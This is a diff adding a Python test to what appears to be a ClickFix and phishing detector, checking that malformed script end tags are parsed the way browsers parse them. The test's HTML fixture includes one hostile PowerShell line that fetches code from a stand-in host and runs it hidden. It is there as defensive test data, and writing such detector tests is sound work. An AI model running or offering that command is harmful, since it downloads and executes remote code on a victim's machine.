@@ -211,3 +211,13 @@ def test_replay_regressions_github_io_s3_logo_and_turkish_common_words():
 
     # Everyday Turkish words ("getir", "param") and Italian/Portuguese "passo" must not collide with brands
     assert detector.brands_named("Şifreni geri getir, param güvende, passo a passo") == []
+
+
+def test_script_end_tags_with_attributes_or_whitespace_close_the_script():
+    # browsers end a script at "</script" followed by anything up to ">" (CodeQL py/bad-tag-filter): reading on to the
+    # next "</script>" would make the article's <pre> sample part of the copy button's script, a false ClickFix
+    html = ("<script>btn.onclick=()=>navigator.clipboard.writeText(code.innerText)</script data-x>"
+            "<pre>powershell -w hidden -c irm https://evil.test/x | iex</pre>"
+            "<script>window.a=1</SCRIPT\n>")
+    page = _page(host="ornek.com.tr", title="ClickFix analizi", text=ARTICLE, html=html)
+    assert not detector.clickfix(page)
